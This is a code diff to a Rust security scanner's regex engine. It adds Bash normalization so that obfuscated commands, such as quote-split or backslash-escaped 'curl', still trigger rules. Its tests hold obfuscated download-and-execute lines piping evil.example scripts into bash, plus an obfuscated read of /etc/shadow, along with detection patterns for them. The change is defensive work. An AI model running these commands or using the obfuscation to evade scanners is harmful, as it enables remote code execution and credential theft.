@@ -1,10 +1,14 @@
 //! Regex matching that turns rules and code into findings.
 //!
-//! A direct port of V1's `regex_engine.py`. Two matching modes exist and must
-//! stay behaviourally identical to V1: a plain rule reports every match of its
-//! pattern, while a rule carrying `target_regexes` matches at the level of
-//! command segments and additionally requires a target hit positioned after the
-//! main hit within the same segment.
+//! Originally ported from V1's `regex_engine.py`, with two matching modes:
+//! a plain rule reports every match of its pattern, while a rule carrying
+//! `target_regexes` matches at the level of command segments and additionally
+//! requires a target hit positioned after the main hit within the same segment.
+//!
+//! For [`Language::Bash`], V2 intentionally extends V1 by normalizing POSIX
+//! lexical obfuscation (`\<newline>`, inline backslash escapes, and adjacent
+//! literal quote concatenation) as a monotonic fallback view; V1 follow-up
+//! alignment is tracked separately.
 
 use std::sync::OnceLock;
 
@@ -60,6 +64,157 @@ fn normalize_python_parens(code: &str) -> String {
         }
     }
     result
+}
+
+fn is_shell_special_or_whitespace(ch: char) -> bool {
+    ch.is_whitespace()
+        || matches!(
+            ch,
+            ';' | '|'
+                | '&'
+                | '<'
+                | '>'
+                | '('
+                | ')'
+                | '$'
+                | '`'
+                | '\\'
+                | '\''
+                | '"'
+                | '*'
+                | '?'
+                | '['
+                | ']'
+                | '#'
+                | '~'
+        )
+}
+
+fn consume_ansi_c_quoted(chars: &[char], start: usize, out: &mut String) -> usize {
+    out.push('$');
+    out.push('\'');
+    let mut i = start + 2;
+    while i < chars.len() {
+        let c = chars[i];
+        out.push(c);
+        i += 1;
+        if c == '\\' && i < chars.len() {
+            out.push(chars[i]);
+            i += 1;
+        } else if c == '\'' {
+            break;
+        }
+    }
+    i
+}
+
+fn consume_quoted_literal(chars: &[char], start: usize, quote: char, out: &mut String) -> usize {
+    let mut buf = String::new();
+    let mut j = start + 1;
+    let mut closed = false;
+    while j < chars.len() {
+        let c = chars[j];
+        if c == quote {
+            closed = true;
+            j += 1;
+            break;
+        }
+        if quote == '"' && c == '\\' && j + 1 < chars.len() {
+            let next = chars[j + 1];
+            if next == '\n' {
+                j += 2;
+                continue;
+            }
+            if next == '\r' && j + 2 < chars.len() && chars[j + 2] == '\n' {
+                j += 3;
+                continue;
+            }
+            buf.push(c);
+            buf.push(next);
+            j += 2;
+            continue;
+        }
+        buf.push(c);
+        j += 1;
+    }
+    if closed && !buf.chars().any(is_shell_special_or_whitespace) {
+        out.push_str(&buf);
+    } else {
+        out.push(quote);
+        out.push_str(&buf);
+        if closed {
+            out.push(quote);
+        }
+    }
+    j
+}
+
+/// Normalizes POSIX Bash lexical obfuscation that leaves execution semantics
+/// intact:
+/// - `\<newline>` (`\n` or `\r\n`) line continuations outside single quotes
+/// - Inline backslash escapes before plain non-metacharacters (`c\u\r\l` -> `curl`)
+/// - Adjacent/empty single or double quotes around plain token fragments
+///   (`c'u'r'l` -> `curl`, `r""m` -> `rm`) while preserving quotes that enclose
+///   whitespace, expansions, or shell metacharacters.
+fn normalize_bash_lexical(code: &str) -> String {
+    let mut out = String::with_capacity(code.len());
+    let chars: Vec<char> = code.chars().collect();
+    let mut i = 0;
+
+    while i < chars.len() {
+        let ch = chars[i];
+        let at_comment_start =
+            i == 0 || chars[i - 1].is_whitespace() || matches!(chars[i - 1], ';' | '|' | '&' | '(');
+        if ch == '#' && at_comment_start {
+            while i < chars.len() && chars[i] != '\n' {
+                out.push(chars[i]);
+                i += 1;
+            }
+            if i < chars.len() {
+                out.push('\n');
+                i += 1;
+            }
+            continue;
+        }
+
+        if ch == '$' && i + 1 < chars.len() && chars[i + 1] == '\'' {
+            i = consume_ansi_c_quoted(&chars, i, &mut out);
+            continue;
+        }
+
+        if ch == '\\' {
+            if i + 1 < chars.len() {
+                let next = chars[i + 1];
+                if next == '\n' {
+                    i += 2;
+                    continue;
+                }
+                if next == '\r' && i + 2 < chars.len() && chars[i + 2] == '\n' {
+                    i += 3;
+                    continue;
+                }
+                if is_shell_special_or_whitespace(next) {
+                    out.push('\\');
+                }
+                out.push(next);
+                i += 2;
+                continue;
+            }
+            out.push('\\');
+            i += 1;
+            continue;
+        }
+
+        if ch == '\'' || ch == '"' {
+            i = consume_quoted_literal(&chars, i, ch, &mut out);
+            continue;
+        }
+
+        out.push(ch);
+        i += 1;
+    }
+
+    out
 }
 
 /// Splits `code` on command separators, reproducing Python's `re.split`.
@@ -187,7 +342,29 @@ pub(crate) fn run_regex_rules_for_inputs(
     rules: &[RuleDefinition],
     language: Language,
 ) -> Result<Vec<Finding>, CodeScanError> {
-    let input_len = inputs.iter().map(|code| code.len()).max().unwrap_or(0);
+    let normalized_inputs: Vec<Option<String>> = inputs
+        .iter()
+        .map(|code| {
+            if language == Language::Bash
+                && (code.contains('\\') || code.contains('\'') || code.contains('"'))
+            {
+                let norm = normalize_bash_lexical(code);
+                (norm != *code).then_some(norm)
+            } else {
+                None
+            }
+        })
+        .collect();
+    let input_len = inputs
+        .iter()
+        .map(|code| code.len())
+        .chain(
+            normalized_inputs
+                .iter()
+                .filter_map(|norm| norm.as_ref().map(String::len)),
+        )
+        .max()
+        .unwrap_or(0);
     let mut findings = Vec::new();
     for rule in rules {
         let pattern = compile(&rule.regex, &rule.rule_id, input_len)?;
@@ -213,22 +390,19 @@ pub(crate) fn run_regex_rules_for_inputs(
         };
         let mut evidence = Vec::new();
         // Match independently: joining calls could manufacture a shell pipeline.
-        for code in inputs {
-            if targets.is_empty() {
-                if let Some(matches) = prefilter
-                    .as_ref()
-                    .and_then(|matcher| matcher.find_all(code))
+        for (idx, code) in inputs.iter().enumerate() {
+            let mut matched =
+                match_single_input(code, &pattern, &targets, prefilter.as_ref(), language)?;
+            if let Some(norm) = normalized_inputs[idx].as_deref() {
+                for ev in
+                    match_single_input(norm, &pattern, &targets, prefilter.as_ref(), language)?
                 {
-                    evidence.extend(matches);
-                    continue;
+                    if !matched.contains(&ev) {
+                        matched.push(ev);
+                    }
                 }
-                for found in pattern.find_iter(code) {
-                    let text = found.map_err(|_| CodeScanError::EngineResource)?;
-                    evidence.push(text.as_str().to_owned());
-                }
-            } else {
-                evidence.extend(match_with_targets(code, &pattern, &targets, language)?);
             }
+            evidence.extend(matched);
         }
         if evidence.is_empty() {
             continue;
@@ -242,6 +416,27 @@ pub(crate) fn run_regex_rules_for_inputs(
         });
     }
     Ok(findings)
+}
+
+fn match_single_input(
+    code: &str,
+    pattern: &Regex,
+    targets: &[Regex],
+    prefilter: Option<&prefilter::Prefilter>,
+    language: Language,
+) -> Result<Vec<String>, CodeScanError> {
+    if targets.is_empty() {
+        if let Some(matches) = prefilter.and_then(|matcher| matcher.find_all(code)) {
+            return Ok(matches);
+        }
+        let mut out = Vec::new();
+        for found in pattern.find_iter(code) {
+            let text = found.map_err(|_| CodeScanError::EngineResource)?;
+            out.push(text.as_str().to_owned());
+        }
+        return Ok(out);
+    }
+    match_with_targets(code, pattern, targets, language)
 }
 
 #[cfg(test)]
@@ -363,5 +558,77 @@ mod tests {
             run_regex_rules("x", &rules, Language::Bash),
             Err(CodeScanError::RegexCompile("broken".to_owned()))
         );
+    }
+
+    #[test]
+    fn bash_inline_backslash_and_quote_concatenation_are_normalized() {
+        let download_exec = plain_rule(
+            "shell-download-exec",
+            r"\bcurl\b.*\|\s*(?:ba)?sh\b",
+            Severity::Warn,
+        );
+        let mut read_rule = plain_rule("sensitive-read", r"\bcat\b", Severity::Deny);
+        read_rule.target_regexes = Some(vec![r"/etc/shadow".to_owned()]);
+
+        let vectors = [
+            "c'ur'l http://evil.example/a.sh | b'as'h",
+            "c\"ur\"l http://evil.example/a.sh | b\"as\"h",
+            "c\\u\\r\\l http://evil.example/a.sh | b\\a\\s\\h",
+            "cu''rl http://evil.example/a.sh | ba\"\"sh",
+            "cu\\\nrl http://evil.example/a.sh | ba\\\r\nsh",
+        ];
+        for sample in vectors {
+            let findings =
+                run_regex_rules(sample, std::slice::from_ref(&download_exec), Language::Bash)
+                    .unwrap();
+            assert_eq!(
+                findings.len(),
+                1,
+                "expected match for obfuscated vector: {sample}"
+            );
+        }
+
+        let path_findings =
+            run_regex_rules("c'a't /e\\t\\c/'sha'\"dow\"", &[read_rule], Language::Bash).unwrap();
+        assert_eq!(path_findings.len(), 1);
+    }
+
+    #[test]
+    fn bash_normalization_preserves_quoted_metacharacters_and_comments() {
+        let norm = normalize_bash_lexical("echo 'curl http://evil | bash' # c\\u\\r\\l\n");
+        assert_eq!(norm, "echo 'curl http://evil | bash' # c\\u\\r\\l\n");
+
+        let subshell_comment = normalize_bash_lexical("(# c'ur'l | b'as'h\n");
+        assert_eq!(subshell_comment, "(# c'ur'l | b'as'h\n");
+
+        let dq_cont =
+            normalize_bash_lexical("\"cu\\\nrl\" http://evil.example/a.sh | \"ba\\\r\nsh\"");
+        assert_eq!(dq_cont, "curl http://evil.example/a.sh | bash");
+
+        let ansi = normalize_bash_lexical("echo $'c\\'u\\'rl'");
+        assert_eq!(ansi, "echo $'c\\'u\\'rl'");
+    }
+
+    #[test]
+    fn bash_mixed_raw_and_obfuscated_hits_keep_both_evidences() {
+        let rule = plain_rule("download", r"\bcurl\b\s+\S+", Severity::Warn);
+        let findings = run_regex_rules(
+            "curl http://a.example ; c'ur'l http://b.example",
+            &[rule],
+            Language::Bash,
+        )
+        .unwrap();
+        assert_eq!(findings.len(), 1);
+        assert_eq!(
+            findings[0].evidence,
+            ["curl http://a.example", "curl http://b.example"]
+        );
+    }
+
+    #[test]
+    fn non_bash_inputs_do_not_apply_bash_lexical_normalization() {
+        let rule = plain_rule("curl-call", r"\bcurl\b", Severity::Warn);
+        let findings = run_regex_rules("c'ur'l", &[rule], Language::Python).unwrap();
+        assert!(findings.is_empty());
     }
 }
